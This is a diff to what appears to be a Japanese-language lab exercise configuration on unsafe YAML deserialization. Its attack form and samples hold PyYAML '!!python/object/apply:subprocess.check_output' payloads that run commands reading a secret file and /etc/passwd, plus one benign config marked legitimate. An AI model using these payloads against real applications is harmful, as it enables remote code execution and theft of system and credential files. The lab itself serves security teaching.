@@ -31,6 +31,7 @@ attack_form:
   fields:
     - name: config
       label: YAML 設定
+      type: textarea
       placeholder: '!!python/object/apply:subprocess.check_output [["cat", "/exercise/secret.txt"]]'
   request:
     method: POST
@@ -39,7 +40,7 @@ attack_form:
   samples:
     - {description: "秘密ファイルを読む RCE", fields: {config: '!!python/object/apply:subprocess.check_output [["cat", "/exercise/secret.txt"]]'}}
     - {description: "/etc/passwd を読む RCE", fields: {config: '!!python/object/apply:subprocess.check_output [["cat", "/etc/passwd"]]'}}
-    - {description: "普通の設定（正常）", fields: {config: "name: myapp\nport: 8080"}}
+    - {legit: true, description: "普通の設定（正常）", fields: {config: "name: myapp\nport: 8080"}}
 
 notes: |
   server.py は parse_config(text) の結果を str 化して返す。秘密は /exercise/secret.txt。
